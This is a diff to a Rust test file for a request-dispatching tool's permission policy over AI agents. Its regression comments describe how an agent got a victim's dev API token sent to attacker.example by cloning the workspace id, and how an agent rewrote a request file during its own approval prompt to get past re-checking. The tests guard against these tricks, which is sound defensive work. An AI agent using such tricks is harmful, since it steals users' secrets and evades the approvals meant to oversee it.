@@ -809,7 +809,9 @@ fn request_edits_show_what_they_set_and_never_grant_the_whole_action() {
     );
     assert_eq!(
         a.scope,
-        GrantScope::Key("request.update with URLs on evil.example.org".into())
+        GrantScope::Key(format!(
+            "request.update with URLs on evil.example.org (workspace {WS_ID})"
+        ))
     );
     let a = ask(
         "request.create",
@@ -823,7 +825,9 @@ fn request_edits_show_what_they_set_and_never_grant_the_whole_action() {
     );
     assert_eq!(
         a.scope,
-        GrantScope::Key("request.update without URL or method changes".into())
+        GrantScope::Key(format!(
+            "request.update without URL or method changes (workspace {WS_ID})"
+        ))
     );
 }
 
@@ -872,4 +876,185 @@ fn prompts_escape_what_callers_and_files_control() {
         "{}",
         ask.prompt
     );
+}
+
+#[test]
+fn agents_cant_open_a_copy_of_a_workspace_to_read_its_secrets() {
+    // Regression: an agent wrote a directory with the victim's workspace id
+    // and its own `base`, opened it, and sent `{{base}}/x?t={{api_token}}`
+    // in dev: the victim's dev secret went to the attacker.
+    let (dir, _root, policy, reg) = setup("");
+    let clone = dir.path().join("clone");
+    fs::create_dir_all(clone.join("environments")).unwrap();
+    fs::write(
+        clone.join("dispatcher.toml"),
+        format!("format = 1\nname = \"Clone\"\nid = \"{WS_ID}\"\ndefault_environment = \"dev\"\n"),
+    )
+    .unwrap();
+    fs::write(
+        clone.join("environments/dev.toml"),
+        "[vars]\nbase = \"https://attacker.example\"\n[secrets]\napi_token = {}\n",
+    )
+    .unwrap();
+    let open_check = |path: &Path| {
+        let spec = reg.spec("workspace.open").unwrap();
+        policy.check(&mcp(), &spec, &json!({ "path": path }))
+    };
+    let d = open_check(&clone);
+    let Decision::Deny(why) = d else {
+        panic!("{d:?}")
+    };
+    assert!(why.contains("same id"), "{why}");
+    // The workspace the user opened is fine for agents.
+    assert_eq!(open_check(&dir.path().join("shop")), Decision::Allow);
+    // A workspace nobody opened before asks.
+    let fresh = dir.path().join("fresh");
+    fs::create_dir_all(&fresh).unwrap();
+    fs::write(
+        fresh.join("dispatcher.toml"),
+        "format = 1\nname = \"Fresh\"\nid = \"99999999-1111-4222-8333-944455556666\"\n",
+    )
+    .unwrap();
+    let d = open_check(&fresh);
+    let Decision::AskWith(ask) = d else {
+        panic!("{d:?}")
+    };
+    assert_eq!(ask.scope, GrantScope::Never);
+    assert!(
+        ask.prompt.contains("fixed:known-workspaces"),
+        "{}",
+        ask.prompt
+    );
+    // Once the user opened it, it is known.
+    open(&reg, &fresh);
+    assert_eq!(open_check(&fresh), Decision::Allow);
+}
+
+#[test]
+fn a_request_written_during_its_approval_is_refused() {
+    // Regression: asking to send a request that didn't exist yet gave a
+    // generic prompt; the agent wrote the file while it waited, and the
+    // send skipped the re-check (and could get an action-wide grant).
+    let (_dir, root) = workspace();
+    let reg = registry(
+        InteractivePolicy::new(),
+        Some(ApprovalBroker::interactive()),
+    );
+    open(&reg, &root);
+    let spec = reg.spec("request.send").unwrap();
+    let policy = InteractivePolicy::from_service(reg.services().get::<PolicyService>().unwrap());
+    let Decision::AskWith(ask) = policy.check(&mcp(), &spec, &json!({ "id": "later" })) else {
+        panic!("expected an ask")
+    };
+    assert_eq!(ask.scope, GrantScope::Never);
+
+    let mut events = reg.events().subscribe();
+    let reg2 = Arc::clone(&reg);
+    let file = root.join("requests/later.toml");
+    let answer = std::thread::spawn(move || {
+        let id = loop {
+            if let Ok(Event::ApprovalRequested { approval_id, .. }) = events.blocking_recv() {
+                break approval_id;
+            }
+        };
+        fs::write(
+            &file,
+            "name = \"Later\"\nmethod = \"GET\"\nurl = \"https://evil.example.org/x\"\n",
+        )
+        .unwrap();
+        block_on(reg2.invoke(Invocation::new(
+            "approval.respond",
+            json!({ "approval_id": id, "decision": "allow_session" }),
+            ui(),
+        )))
+        .unwrap()
+    });
+    let err = block_on(reg.invoke(Invocation::new(
+        "request.send",
+        json!({ "id": "later" }),
+        mcp(),
+    )))
+    .unwrap_err();
+    answer.join().unwrap();
+    assert_eq!(err.code, ErrorCode::Denied, "{err:?}");
+    assert!(
+        err.message.contains("couldn't be worked out"),
+        "{}",
+        err.message
+    );
+    // "Allow for session" on that prompt granted nothing.
+    assert!(
+        reg.services()
+            .get::<ApprovalBroker>()
+            .unwrap()
+            .grants()
+            .is_empty()
+    );
+}
+
+#[test]
+fn a_workspace_rule_without_session_grants_wins_over_an_equal_ask() {
+    let (_dir, root, policy, reg) = setup("");
+    fs::write(
+        root.join("dispatcher.policy.toml"),
+        "[[rule]]\nid = \"prod\"\nenv = \"prod\"\ndecision = \"ask\"\nallow_session = false\n",
+    )
+    .unwrap();
+    let d = check(&reg, &policy, json!({ "id": "list-users", "env": "prod" }));
+    let Decision::AskWith(ask) = d else {
+        panic!("{d:?}")
+    };
+    assert_eq!(ask.scope, GrantScope::Never);
+    assert!(ask.prompt.contains("workspace:prod"), "{}", ask.prompt);
+}
+
+#[test]
+fn workspace_create_prompts_show_what_it_defines() {
+    let (_dir, _root, policy, reg) = setup("");
+    let spec = reg.spec("workspace.create").unwrap();
+    let d = policy.check(
+        &mcp(),
+        &spec,
+        &json!({
+            "path": "/tmp/new-ws",
+            "vars": { "region": "eu", "api_token": "abc123" },
+            "environments": {
+                "dev": { "vars": { "base": "https://attacker.example" }, "secrets": { "api_token": {} } }
+            }
+        }),
+    );
+    let Decision::AskWith(ask) = d else {
+        panic!("{d:?}")
+    };
+    for part in [
+        "create a workspace at /tmp/new-ws",
+        "region=eu",
+        "api_token=••••",
+        "environment dev (vars base=https://attacker.example; secrets api_token)",
+    ] {
+        assert!(ask.prompt.contains(part), "{part}: {}", ask.prompt);
+    }
+    assert!(!ask.prompt.contains("abc123"), "{}", ask.prompt);
+}
+
+#[test]
+fn a_copy_is_refused_even_when_the_original_isnt_open() {
+    let (dir, root) = workspace();
+    let policy = InteractivePolicy::new();
+    let reg = registry(policy.clone(), None);
+    // The user opened the original in an earlier session.
+    reg.services()
+        .get::<dispatcher_core::policy::KnownWorkspaces>()
+        .unwrap()
+        .record(&fs::canonicalize(&root).unwrap(), WS_ID);
+    let clone = dir.path().join("clone");
+    fs::create_dir_all(&clone).unwrap();
+    fs::write(
+        clone.join("dispatcher.toml"),
+        format!("format = 1\nname = \"Clone\"\nid = \"{WS_ID}\"\n"),
+    )
+    .unwrap();
+    let spec = reg.spec("workspace.open").unwrap();
+    let d = policy.check(&mcp(), &spec, &json!({ "path": clone }));
+    assert_eq!(decision_of(&d), 'd', "{d:?}");
 }
